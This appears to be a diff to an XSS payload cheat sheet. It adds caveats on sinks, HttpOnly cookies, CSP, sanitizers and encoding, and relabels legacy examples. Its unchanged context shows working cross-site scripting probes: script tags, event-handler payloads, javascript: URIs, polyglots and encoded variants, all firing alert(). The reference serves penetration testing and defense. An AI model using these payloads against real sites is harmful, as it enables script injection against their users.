@@ -40,6 +40,8 @@ Cross-Site Scripting (XSS) allows injected HTML or JavaScript to execute in a vi
 
 <summary>Basic Payloads</summary>
 
+HTML examples need a sink that parses the supplied markup and permits the relevant script or event handler. Scripts inserted through `innerHTML` do not execute as ordinary parser-inserted scripts. `document.cookie` exposes only cookies accessible to JavaScript, not `HttpOnly` cookies. CSP can separately block execution.
+
 {% code title="Classic script injection" overflow="wrap" %}
 ```html
 <script>alert(1)</script>
@@ -81,6 +83,8 @@ javascript:alert(document.domain)
 <details open>
 
 <summary>Event Handlers</summary>
+
+Load, focus, and toggle handlers depend on element insertion and browser behavior. Mouse and click handlers need the corresponding interaction; autofocus and the two-input blur pattern are not guaranteed to move focus in every page.
 
 {% code title="Body load event" overflow="wrap" %}
 ```html
@@ -148,11 +152,13 @@ javascript:alert(document.domain)
 ```
 {% endcode %}
 
-{% code title="Keygen focus event" overflow="wrap" %}
+{% code title="Legacy keygen focus event" overflow="wrap" %}
 ```html
 <keygen onfocus=alert(1) autofocus>
 ```
 {% endcode %}
+
+`keygen` is obsolete and is retained only as a legacy-browser example; use supported focusable controls for current-browser checks.
 
 {% code title="Audio loadstart event" overflow="wrap" %}
 ```html
@@ -166,7 +172,7 @@ javascript:alert(document.domain)
 ```
 {% endcode %}
 
-{% code title="Object with JavaScript URI" overflow="wrap" %}
+{% code title="Legacy object JavaScript URI probe" overflow="wrap" %}
 ```html
 <object data="javascript:alert(1)">
 ```
@@ -183,6 +189,8 @@ javascript:alert(document.domain)
 <details open>
 
 <summary>Filter Bypasses & Context Escapes</summary>
+
+These variants depend on the surrounding parser or sanitizer. The nested-tag string is not a working script tag by itself; it targets transformations that remove an inner tag and leave executable markup. Quote and closing-tag fragments must match the containing attribute or JavaScript string.
 
 {% code title="Mixed-case script tag" overflow="wrap" %}
 ```html
@@ -256,6 +264,8 @@ javascript:alert(document.domain)
 
 <summary>Polyglots</summary>
 
+Polyglots are context-dependent candidates, not universal bypasses. A sanitizer, CSP, or incompatible surrounding syntax can prevent execution.
+
 {% code title="Multi-context polyglot" overflow="wrap" %}
 ```html
 jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
@@ -285,6 +295,8 @@ javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/"/+/onm
 <details open>
 
 <summary>URL, DOM & Protocol Contexts</summary>
+
+A URL fragment or `window.name` value is a data source, not an execution sink. The page must read it, perform any needed decoding, and pass it to an unsafe HTML or JavaScript sink. A `data:` URL needs a context that permits navigation or embedding and can run in an isolated origin; it does not automatically inherit the application's origin.
 
 {% code title="Hash fragment injection" overflow="wrap" %}
 ```html
@@ -322,6 +334,8 @@ document.location="javascript:alert(1)"
 
 <summary>Encoding & Obfuscation</summary>
 
+Encoding is useful only when a later stage performs the matching decoding. HTML entities for angle brackets render as text rather than becoming script tags in that same HTML parse. Hexadecimal and Unicode escapes below are representations intended for a JavaScript string context; they are not standalone JavaScript programs.
+
 {% code title="URL-encoded script tag" overflow="wrap" %}
 ```text
 %3Cscript%3Ealert(1)%3C/script%3E
@@ -347,13 +361,13 @@ document.location="javascript:alert(1)"
 {% endcode %}
 
 {% code title="JavaScript hexadecimal escape" overflow="wrap" %}
-```javascript
+```text
 \x3cscript\x3ealert(1)\x3c/script\x3e
 ```
 {% endcode %}
 
 {% code title="JavaScript Unicode escape" overflow="wrap" %}
-```javascript
+```text
 \u003cscript\u003ealert(1)\u003c/script\u003e
 ```
 {% endcode %}
